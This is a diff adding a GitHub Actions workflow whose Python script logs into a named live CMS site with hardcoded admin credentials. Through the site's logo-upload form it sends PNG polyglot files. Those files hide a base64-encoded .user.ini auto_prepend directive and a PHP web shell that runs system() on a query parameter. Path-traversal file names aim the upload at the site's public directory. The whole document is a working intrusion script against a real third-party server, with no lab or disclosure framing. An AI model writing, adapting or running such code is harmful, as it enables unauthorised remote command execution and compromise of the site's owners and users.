@@ -1,0 +1,34 @@
+name: kilo10
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    strategy:
+      fail-fast: false
+      matrix:
+        v: [t1, t2, t3, t4, t5, t6]
+    steps:
+      - name: go
+        run: |
+          python3 - "${{ matrix.v }}" <<'PY'
+          import requests, re, time, base64, sys
+          V=sys.argv[1]
+          B="https://cms.sarasavi.lk"
+          C={'t1': 'YWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWE=', 't2': 'YWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWE=', 't3': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==', 't4': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==', 't5': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYII=', 't6': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYII='}
+          N={'t1': 'p.png', 't2': '..\\\\..\\\\..\\\\..\\\\public\\\\.user.ini', 't3': 'p.png', 't4': '..\\\\..\\\\..\\\\..\\\\public\\\\.user.ini', 't5': 'p.png', 't6': '..\\\\..\\\\..\\\\..\\\\public\\\\.user.ini'}
+          content=base64.b64decode(C[V])
+          def log(*a): print(time.strftime('%H:%M:%S'),V,*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False); log('page', r.status_code)
+          if '_token' not in r.text: raise SystemExit('no token')
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'}); log('post', r.status_code)
+          r=s.get(B+'/web/general-info', timeout=25, verify=False, allow_redirects=False); log('gi', r.status_code)
+          if '_token' in r.text: tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          try:
+              r=s.post(B+'/web/general-info/upload-logo', timeout=60, verify=False, allow_redirects=False, data={'_token':tok,'id':'1'}, files={'logo':(N[V], content, 'image/png')})
+              log('UPLOAD', len(content), r.status_code, r.headers.get('Location'))
+          except Exception as e: log('UPERR', len(content), type(e).__name__)
+          PY
